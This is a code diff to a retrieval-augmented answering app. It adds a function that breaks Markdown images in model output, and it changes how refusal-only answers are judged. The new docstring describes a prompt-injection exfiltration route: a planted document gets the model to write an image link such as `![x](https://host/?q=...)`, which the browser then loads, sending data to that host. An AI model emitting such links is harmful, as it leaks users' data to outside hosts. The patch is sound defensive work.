@@ -15,7 +15,7 @@ import re
 from pathlib import Path
 
 import config
-from rag.answer_metrics import extract_numbers, is_refusal
+from rag.answer_metrics import extract_numbers, is_refusal, only_describes_sources
 from rag.verify import split_sentences
 
 _CITATION_RE = re.compile(r"\[S(\d+)\]")
@@ -256,6 +256,16 @@ def format_location(source: str, meta: dict | None) -> str:
     return f"{source} · p.{page}" if page else source
 
 
+def without_images(text: str) -> str:
+    """Break Markdown images, so model text cannot make the browser call a URL.
+
+    A planted document can get the model to write `![x](https://host/?q=...)`,
+    and Streamlit would load it, sending whatever the URL carries to that host.
+    A zero-width space, not a backslash: "high![S1]" must still become a badge.
+    """
+    return text.replace("![", "!\u200b[")
+
+
 def style_citations(answer_text: str, n_sources: int) -> str:
     """Escape answer HTML and turn each [S#] into a styled inline badge.
 
@@ -263,7 +273,7 @@ def style_citations(answer_text: str, n_sources: int) -> str:
     hallucinated reference) get `cite-bad`, so the problem is visible in the text
     itself and not only in the verification panel. Markdown is left intact.
     """
-    escaped = html.escape(answer_text, quote=False)
+    escaped = html.escape(without_images(answer_text), quote=False)
 
     def repl(m: re.Match) -> str:
         n = int(m.group(1))
@@ -432,12 +442,14 @@ def answer_declined(text: str, report) -> bool:
     since the red-team scripts read its invalid citations; only the badge and
     the line under it change here. An invented [S#] stays an issue, and so does
     a figure in a sentence that is not itself a refusal ("Revenue was 999
-    million. The sources do not mention the margin."): `verify_answer` checks
-    figures only in cited sentences, so the badge is the only place it shows.
+    million. The sources do not mention the margin."), or any other uncited claim
+    beside the refusal. A sentence that only says what the sources are about
+    ("The passages cover net sales.") claims nothing and keeps the badge.
     """
     if report.invalid_citations or not is_refusal(text):
         return False
-    return not any(extract_numbers(s) and not is_refusal(s) for s in split_sentences(text))
+    claims = [s for s in split_sentences(text) if extract_numbers(s)] + report.uncited_sentences
+    return all(is_refusal(s) or only_describes_sources(s) for s in claims)
 
 
 def explain_grounding(score: float, min_grounding: float, ok: bool, lang: str = "en",
